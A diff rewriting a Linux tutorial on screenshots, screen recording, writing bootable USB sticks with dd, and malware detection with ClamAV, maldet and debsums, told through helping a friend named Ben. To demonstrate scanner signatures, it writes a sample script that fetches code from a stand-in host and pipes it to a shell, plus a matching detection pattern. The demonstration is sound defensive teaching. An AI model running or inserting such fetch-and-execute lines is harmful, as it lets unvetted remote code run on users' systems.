@@ -1,157 +1,205 @@
 ## Utilities
 
-We will discuss various tools that can be used on Linux systems for tasks such as taking screenshots, recording screens, preparing bootable sticks, and detecting malware. It provides brief explanations of each tool and includes installation and usage instructions.
+Ben calls. There is a strange message on his computer, it has become slow, and yesterday it did not want to start at all. You are 300 km away. To help him, you need four things that have little to do with each other and are not found in the other notes. You want to *see* the message. You want to see *how* it comes about. You want to start his computer from something that is certainly healthy. And you want to know whether somebody has changed his programs.
 
-## Taking Screenshots with Scrot
+For each of these there is a small tool, and for each there is a mistake that nearly everybody makes the first time. This note goes through them in this order.
 
-Scrot is a command-line utility for taking screenshots in Linux. It allows you to capture the entire screen, a specific window, or a selected area of the screen. Scrot is available in most Linux distributions, and you can install it using the package manager of your distribution.
+### A picture of the screen
 
-To take a screenshot of the entire screen, use the following command:
+A photo of the screen taken with a phone is what people send if you do not tell them better. On most desktops the key Print opens a small program for screenshots, where you choose the whole screen, a window or an area. From the terminal, and in scripts, `scrot` does it:
 
-```
-scrot screenshot.png
-```
-
-This will save the screenshot as a PNG image in the current working directory. If you want to specify a different directory or file name, provide the desired path and file name as an argument:
-
-```
-scrot /path/to/screenshot.png
-```
-
-To capture the currently focused window, use `-u`:
-
-```
-scrot -u screenshot.png
+```console
+$ scrot screen.png
+$ scrot -u window.png
+$ scrot -a 0,0,640,360 area.png
+$ file *.png | cut -d, -f1,2
+area.png:   PNG image data, 640 x 360
+screen.png: PNG image data, 1280 x 720
+window.png: PNG image data, 697 x 686
 ```
 
-[Scrot's `-u` option](https://manpages.debian.org/testing/scrot/scrot.1.en.html) does not take a window title or ID. To choose a window interactively, use `scrot -s screenshot.png` and click it. Scrot is an X11 tool; native Wayland sessions require a compatible capture tool or desktop screenshot interface.
+Without options it takes the whole screen, with `-u` the window that has the focus, and with `-a` a rectangle. By hand, `scrot -s` is more comfortable: you draw the rectangle with the mouse, or click a window. `-d 5` waits five seconds, so that you can open a menu first. The name may contain the date, and `-e` runs a command with the finished file, which it calls `$f`:
 
-To take a screenshot of a selected area of the screen, use the -s option:
-
-```
-scrot -s screenshot.png
-```
-
-This will allow you to draw a rectangle around the area you want to capture using the mouse.
-
-Scrot also supports a number of additional options, such as -b to include window borders in the screenshot, -d to specify a delay before taking the screenshot, and -e to execute a command after the screenshot is taken. For example, the following command will take a screenshot of the current window with borders, wait for 3 seconds, and then save the screenshot to the Desktop:
-
-```
-scrot -b -d 3 screenshot.png -e 'mv $f ~/Desktop/'
+```console
+$ mkdir -p shots
+$ scrot '%Y-%m-%d_$wx$h.png' -e 'mv $f shots/'
+$ ls shots
+2026-12-28_1280x720.png
 ```
 
-## Recording the Screen with Vokoscreen
+(The quotes are important. `$f` is meant for `scrot`, and in double quotes the shell would replace it.)
 
-Vokoscreen is a graphical tool for recording screencasts in Linux. It allows you to capture the entire screen, a specific window, or a selected area of the screen, and also supports the capture of audio and webcam video.
+![Three pictures of the same screen: all of it, only the window with the focus, and a rectangle](https://github.com/djeada/Linux-Notes/raw/refs/heads/main/notes/resources/plots/utilities_shots.png)
 
-To install Vokoscreen on a Debian-based system, use the following command:
+If `scrot` gives you a black picture or an error, the desktop probably does not run on X11 but on Wayland. `echo $XDG_SESSION_TYPE` tells you. Under X11 every program can look at the whole screen and listen to all keys, also when you type a password into another window. Wayland has put an end to this, and a program must ask the desktop. There, use the key Print, or `grim` in small compositors such as Sway.
 
-```
-apt install vokoscreen
-```
+Before you send a picture, look at it once more as a stranger would. The address bar, the names in the prompt and the mail in the background are in it too. And if the message is text, let Ben copy the text. You can search for it, and he saves two megabytes.
 
-To start the program, simply run the `vokoscreenNG` command. This will open the Vokoscreen window, which provides a number of options for configuring the screen recording.
+### A film of the screen
 
-![Screenshot from 2022-09-21 11-15-03](https://user-images.githubusercontent.com/37275728/191465681-8b4915ad-b8a5-4a69-b05b-d3b25b5e2d95.png)
+Some faults are easier to show than to describe. GNOME records the screen from the same menu as its screenshots. For more control, for sound and a camera, there are `vokoscreen-ng` (small and simple, the package had the name `vokoscreen` before) and OBS Studio (large, for people who do this often). In a script, `ffmpeg` can do it. This takes three seconds from the display `:1`:
 
-To start the recording, click on the "Start" button and select the area of the screen you want to capture. You can also choose to record audio and webcam video, as well as specify a file name and location for the recording. When you are finished, click on the "Stop" button to end the recording.
-
-## Preparing a Bootable USB Stick with USBImager
-
-USBImager is a graphical utility for creating bootable USB sticks in Linux. It allows you to write an image file to a USB drive, making it possible to boot a computer from the USB drive. USBImager is lightweight and cross-platform, supporting raw disk images, compressed images, and ISO files. This makes it a versatile choice for creating installation media for Linux distributions and other operating systems.
-
-To install USBImager, download the appropriate package from the official USBImager GitHub releases page and install it using your system's package manager or by extracting the archive.
-
-![Screenshot from 2022-09-06 22-47-32](https://user-images.githubusercontent.com/37275728/188735068-290204a3-e986-49e7-be72-3caf4fa95644.png)
-
-Using USBImager involves a few simple steps:
-
-I. Insert your USB drive and open USBImager.
-
-II. Click the browse button (marked with `...`) to select the image file you want to write. This can be an ISO, IMG, or compressed archive containing a disk image.
-
-III. Select the target USB device from the dropdown menu. Make sure to choose the correct device to avoid overwriting data on other drives.
-
-IV. Click the "Write" button to begin writing the image to the USB drive. The progress bar will indicate how far along the process is.
-
-V. Once the write process is complete, safely eject the USB drive. You can now use it to boot a computer from the written image.
-
-USBImager can also read a disk image from a USB device, which is useful for creating backups of bootable drives. To do this, select the USB device, specify an output file name, and click "Read."
-
-For command-line users who prefer a terminal-based approach, the `dd` command is a common alternative for writing images to USB drives:
-
-```bash
-sudo dd if=/path/to/image.iso of=/dev/sdX bs=4M status=progress
-sync
+```console
+$ ffmpeg -loglevel error -f x11grab -framerate 10 -video_size 1280x720 -i :1 -t 3 -pix_fmt yuv420p film.mp4
+$ ffprobe -v error -show_entries stream=codec_name,width,height,duration -of csv=p=0 film.mp4
+h264,1280,720,3.000000
 ```
 
-Replace `/dev/sdX` with the correct device identifier for your USB drive. The `sync` command ensures all data has been flushed to the device before removal.
+Without `-pix_fmt yuv420p` the film has colours of a finer kind, which `ffmpeg` plays and many browsers do not. The file is then "broken" only on Ben's side. To cut and shrink a recording afterwards: `ffmpeg -ss 5 -to 20 -i long.mp4 -crf 30 short.mp4`. `-crf` is the loss of quality, from 0 (none) to 51, and 23 if you say nothing.
 
-## Malware Detection with Maldet
+If everything happens in a terminal, do not make a film at all. `asciinema rec demo.cast` records the *text* and the time of each character. The result can be played with `asciinema play demo.cast`, stopped and copied from. The classic `script` does nearly the same and is installed everywhere. We recorded the same ten seconds in different ways:
 
-One tool that can be used for malware detection is Maldet (short for Linux Malware Detect). Maldet is an open-source antivirus and malware scanning tool that uses a combination of signature-based and heuristic-based detection methods to identify and remove malware. It is specifically designed to detect and remove malware that targets Linux systems, and is regularly updated with the latest malware definitions.
+![Sizes of the same recording on a logarithmic scale, from the text recording to the GIF](https://github.com/djeada/Linux-Notes/raw/refs/heads/main/notes/resources/plots/utilities_recording.svg)
 
-### Installation
+The text needs 6 kB, the film at least twenty times as much, and the GIF two hundred times. A GIF has no way to say "like the last picture, a bit further down" as cleverly as a film, and it knows only 256 colours. For ten seconds this does not matter. For ten minutes of explanation it decides whether Ben gets it by mail.
 
-To install Maldet on a Debian-based system, use the following commands:
+### A stick that starts a computer
 
-```
-wget https://www.rfxn.com/downloads/maldetect-current.tar.gz
-tar xvfz maldetect-current.tar.gz
-cd maldetect-*/ && sudo ./install.sh
-```
+Ben's computer does not start, or you no longer trust what is on it. Then it should start from a USB stick, with a system of its own. You need the *image* of such a system, usually a file with the ending `.iso`, and it must get onto the stick byte by byte, not as a file. If you copy it with the file manager, you have a stick with one large file on it, and nothing will start.
 
-The directory glob assumes there is one extracted `maldetect-*` directory in the current directory. If there are several, use the exact directory name shown after extraction. Review the publisher's current installation and verification instructions before running the downloaded installer as root.
+We take the smallest image of the Debian installer, 64 MB. (To repair something, a live system such as Debian Live or SystemRescue is better, and the steps are the same.) First check whether it has arrived in one piece:
 
-This will download and extract the latest version of Maldet, and then run the installation script to install the software on the system.
-
-### Scanning for malware
-
-To scan for malware on a Linux system using Maldet, use the following command:
-
-```
-maldet --scan-all /path/to/directory
+```console
+$ url=https://deb.debian.org/debian/dists/trixie/main/installer-amd64/current/images
+$ curl -sSfO $url/netboot/mini.iso
+$ curl -sSf $url/SHA256SUMS | grep ' ./netboot/mini.iso' | sed 's|./netboot/||' | tee SUM
+d69ef04351f88be12f06a226a5b798d561ad4fa317e4ec74f4cce6a621ff9b1e  mini.iso
+$ sha256sum -c SUM
+mini.iso: OK
 ```
 
-Replace /path/to/directory with the path of the directory you want to scan. You can also use the --scan-all flag to scan the entire system.
+A checksum from the same server tells you that the download is undamaged. It does not tell you that nobody has exchanged both files. For that, distributions sign the list of checksums, see [Encryption](https://github.com/djeada/Linux-Notes/blob/main/notes/encryption.md).
 
-For example, to scan the home directory of the current user, use the following command:
+Now the dangerous part. The next command overwrites a whole disk without asking, and it does so with the wrong disk just as quickly. So find out the name of the stick. Run `lsblk` before you plug it in and again afterwards; the new line is it:
 
-```
-maldet --scan-all ~
-```
-
-The scan may take some time, depending on the size of the directory and the number of files it contains. When the scan is complete, Maldet will output a report ID, which can be used to view the scan report and take further action on any infected files that were detected.
-
-### Viewing the scan report
-
-To view the scan report for a particular scan, use the following command:
-
-```
-maldet --report ID
+```console
+$ lsblk -o NAME,SIZE,TYPE,TRAN,MODEL,MOUNTPOINTS
+NAME     SIZE TYPE TRAN   MODEL        MOUNTPOINTS
+sr0     1024M rom  sata   QEMU DVD-ROM
+vda       20G disk virtio
+├─vda1  19.9G part virtio              /
+├─vda14    3M part virtio
+└─vda15  124M part virtio              /boot/efi
+vdb      256M disk virtio
 ```
 
-Replace ID with the report ID of the scan you want to view. The report will show a list of all the files that were scanned, along with any infected files that were detected.
+In our machine, the "stick" is `vdb` with 256 MB. On a real computer it is something like `sdb`, and the column `TRAN` says `usb`. If the desktop has mounted it, unmount it first. Take the name of the whole stick and not the one of a partition, `/dev/sdb` and not `/dev/sdb1`:
 
-### Quarantining infected files
-
-If Maldet detects any infected files during a scan, you can use the following command to quarantine them:
-
+```console
+$ sudo dd if=mini.iso of=/dev/vdb bs=4M conv=fsync
+16+0 records in
+16+0 records out
+67108864 bytes (67 MB, 64 MiB) copied, 0.0454805 s, 1.5 GB/s
+$ sudo cmp -n $(stat -c %s mini.iso) mini.iso /dev/vdb && echo identical
+identical
 ```
-maldet -q ID
+
+`conv=fsync` makes `dd` wait until everything is really on the stick. Without it, `dd` is finished when the data is in memory, and somebody who pulls out the stick at this moment has half a system. (`status=progress` shows how far it is.) `cmp` reads everything back. Cheap sticks lie about their size or lose bits, and it is better to know that now than in Ben's kitchen.
+
+Does it start? We can try it without a second computer, because an emulator takes the stick for a disk:
+
+![The start menu of the Debian installer, from the stick that was written above, in an emulated computer](https://github.com/djeada/Linux-Notes/raw/refs/heads/main/notes/resources/plots/utilities_boot.png)
+
+On the real one, press the key for the boot menu right after switching it on. It is often F12, F9, F8 or Esc, and it is shown for a second.
+
+If you prefer to click: [USBImager](https://gitlab.com/bztsrc/usbimager) is small, runs on Linux, Windows and macOS, reads compressed images, checks what it has written, and shows only removable disks, which is the best protection against the great mistake. "Disks" in GNOME has "Restore Disk Image" for the same purpose. [Ventoy](https://www.ventoy.net/) goes another way. You prepare the stick once, then copy as many `.iso` files onto it as you like, and choose one at the start. An image of the Windows installer cannot be written with `dd`, because it is not made for this. Use Ventoy for it, or Rufus on Windows.
+
+Afterwards the stick looks broken, with a strange size and no place for files. It is not. Remove the traces and give it a new filesystem:
+
+```console
+$ sudo wipefs -q -a /dev/vdb
+/dev/vdb: calling ioctl to re-read partition table: Success
+$ sudo mkfs.vfat -I -n STICK /dev/vdb
+mkfs.fat 4.2 (2021-01-31)
 ```
 
-Replace ID with the report ID of the scan you want to quarantine the infected files for. This will move the infected files to a quarantine directory, where they can be safely removed or further examined.
+The other direction works too. `sudo dd if=/dev/sdb of=stick.img bs=4M` makes an image of a whole stick or a memory card, as a backup of the system on it. For a disk that is dying, use `ddrescue`, which does not stop at every error ([Hardware](https://github.com/djeada/Linux-Notes/blob/main/notes/hardware.md)).
 
-### Challenges
+### Is there something bad on it?
 
-1. Install Scrot on your Linux system and take screenshots of the entire screen, a specific window, and a selected region. Experiment with the delay option (`-d`) and the execute option (`-e`) to automate post-screenshot actions such as moving the file to a specific directory. Document the commands you used and the results.
-2. Use Vokoscreen (or vokoscreenNG) to record a short screencast that demonstrates a specific Linux task, such as navigating the file system or editing a configuration file. Experiment with recording settings including audio capture and output format. Compare the resulting file size and quality across different format options.
-3. Download a Linux distribution ISO and use USBImager (or the `dd` command) to create a bootable USB drive. Boot a computer from the USB drive and verify that the installation media loads correctly. Document each step and explain the precautions necessary to avoid overwriting the wrong drive.
-4. Install Maldet on a test system and perform a full scan of a directory. Review the scan report, and if any files are flagged, practice quarantining them. Explain the difference between signature-based and heuristic-based detection methods that Maldet uses.
-5. Write a shell script that takes a screenshot using Scrot, adds a timestamp to the filename, and saves it to a dedicated screenshots directory. Schedule the script to run automatically at regular intervals using cron and verify that the screenshots are being captured as expected.
-6. Research and install an alternative screenshot tool (such as `maim` or `flameshot`) and compare its features with Scrot. Document the strengths and weaknesses of each tool and explain which one you would recommend for different use cases.
-7. Configure Maldet to run automatic scans on a schedule using cron. Set up email notifications so that scan reports are sent to your email address when malware is detected. Test the configuration by placing a test signature file in the scanned directory.
-8. Use the `dd` command to create a backup image of a USB drive and then restore it to a different drive. Verify the integrity of the restored image by comparing checksums. Discuss scenarios where disk imaging is preferable to file-level backups.
-9. Explore additional Linux utilities for system monitoring and diagnostics (such as `htop`, `ncdu`, or `neofetch`). Install at least two of these tools, use them to gather information about your system, and document their output. Explain how these utilities complement the tools covered in this guide.
-10. Set up a screen recording workflow that captures both video and audio, then use a command-line tool (such as `ffmpeg`) to trim, compress, or convert the recording to a different format. Document the commands and options you used, and discuss how automating video processing tasks can improve productivity.
+Virus scanners exist for Linux too. Before you install one, it helps to know what it does. At its heart it has a long list of *signatures*. The simplest signature is the checksum of a file that is known to be bad. We play it through with ClamAV, the free scanner that is in all distributions, and with a list of our own that has a single entry:
+
+```console
+$ mkdir ben
+$ printf '#!/bin/sh\ncurl -s http://bad.example/x | sh\n' > ben/update.sh
+$ sigtool --md5 ben/update.sh | tee bad.hdb
+9cae5569cca91a5864559d2b728e56a4:44:update.sh
+$ clamscan --no-summary -d bad.hdb ben
+ben/update.sh: update.sh.UNOFFICIAL FOUND
+$ echo '# a harmless comment' >> ben/update.sh
+$ clamscan --no-summary -d bad.hdb ben
+ben/update.sh: OK
+```
+
+One more line, and the scanner no longer knows the file. Better signatures look for a piece that all variants have in common:
+
+```console
+$ echo "Shell.Pipe:0:*:$(printf ' | sh' | od -An -tx1 | tr -d ' \n')" | tee bad.ndb
+Shell.Pipe:0:*:207c207368
+$ clamscan --no-summary -d bad.ndb ben
+ben/update.sh: Shell.Pipe.UNOFFICIAL FOUND
+$ printf 'Never run this: wget -qO- http://some.example | sh\n' > ben/advice.txt
+$ clamscan --no-summary -d bad.ndb ben | sort
+ben/advice.txt: Shell.Pipe.UNOFFICIAL FOUND
+ben/update.sh: Shell.Pipe.UNOFFICIAL FOUND
+```
+
+This one finds the changed script, and also a text that warns against such scripts. Every scanner lives between these two mistakes, missing something and accusing something innocent. The real list of ClamAV has millions of entries, comes with `sudo freshclam`, and needs more than a gigabyte of memory. Most of them are for Windows. So it is useful on a mail server or for files that go on to others, and `clamscan -r -i ~` does no harm on Ben's computer. But "no virus found" means only that nothing from the list was found.
+
+On web servers, the usual intruder is a small PHP file in the directory for uploaded pictures. *Linux Malware Detect* (`maldet`) has signatures for this kind and uses ClamAV as its engine if it is there. It is not in the distributions; you get it from [its page](https://www.rfxn.com/projects/linux-malware-detect/), and you should read what the installer does, because it runs as root. `sudo maldet -a /var/www` scans, `sudo maldet --report` shows the result, and `sudo maldet -q SCANID` moves the finds of a scan to a safe place. (We have not run it here.)
+
+There is a question that can be answered much better than "is this bad?", namely "is this still what was installed?". The package manager knows the checksum of every file that it has brought. Suppose somebody has changed a program:
+
+```console
+$ echo 'and something else' | sudo tee -a /usr/bin/tree > /dev/null
+$ sudo debsums -c
+/usr/bin/tree
+$ sudo apt-get -qq install --reinstall tree > /dev/null
+$ sudo debsums -c
+```
+
+`debsums -c` names the files that are different, here one among thousands, and no list of enemies was necessary. (`dpkg -V` does the same with less comfort, and in the Red Hat family it is `rpm -Va`.) Configuration files are left out, because you are expected to change them. Files that belong to no package, for example in `/usr/local` or in a home directory, are not checked at all.
+
+And now the stick comes back into the story. An intruder who has become root can also change `debsums`, or the list with the checksums, or the kernel, so that everything looks fine. A system cannot examine itself. Start Ben's computer from the stick, mount his disk, and look at it from outside: `sudo debsums --root=/mnt -c`.
+
+If you do find something, do not try to clean it. You know one thing that was changed, and you do not know the others. Save the documents, install the system anew, change the passwords, and find out how it came in, or it will come again. What an intruder on a server leaves in the logs is a subject of [Log Files and Journals](https://github.com/djeada/Linux-Notes/blob/main/notes/log_files_and_journals.md).
+
+With Ben, by the way, it was neither a virus nor an intruder. The disk was full.
+
+### Exercises
+
+**1.** Write a line that takes a picture of the screen every minute, with the time in its name. Then let cron do it. Why does it fail there, although the line works in the terminal?
+
+<details>
+<summary>Answer</summary>
+
+`while sleep 60; do scrot "$HOME/shots/%H-%M.png"; done`. In cron the variable `DISPLAY` is missing, so `scrot` does not know which screen is meant: "Can't open X display". `DISPLAY=:0 scrot ...` in the crontab helps, as long as you are logged in ([Cron Jobs](https://github.com/djeada/Linux-Notes/blob/main/notes/cron_jobs.md)). And ask yourself who will see these pictures.
+
+</details>
+
+**2.** You wrote an image to `/dev/sdb1` instead of `/dev/sdb`. `dd` reported no error, but the computer does not start from the stick. Why?
+
+<details>
+<summary>Answer</summary>
+
+The image contains a partition table and the first piece of the boot loader, and both must lie at the very beginning of the stick. Now they lie at the beginning of the first partition, where the firmware does not look. Write it again, to the whole device.
+
+</details>
+
+**3.** `debsums -c` reports nothing. Name three places where something bad could still be.
+
+<details>
+<summary>Answer</summary>
+
+In files that belong to no package (`/usr/local/bin`, `/opt`, home directories), in configuration (`debsums -ce` looks at it: a line in a crontab, a unit in `/etc/systemd/system`, a key in `authorized_keys`, which even belongs to no package), and in the memory of a running program. And if the intruder was root, the answer itself is worth nothing unless you ask from outside.
+
+</details>
+
+**4.** Compare two ways of sending Ben a demonstration of ten commands in the terminal: a GIF and a file from `asciinema`. Which one would you choose, and when is the other one better?
+
+<details>
+<summary>Answer</summary>
+
+The text recording: it is two hundred times smaller, sharp at every size, and Ben can stop it and copy a command. But he needs a program to play it, or a web page with the player. A GIF is shown by every browser and mail program at once, so it is right for a few seconds in a chat or on a web page. For anything with windows you need a film anyway.
+
+</details>
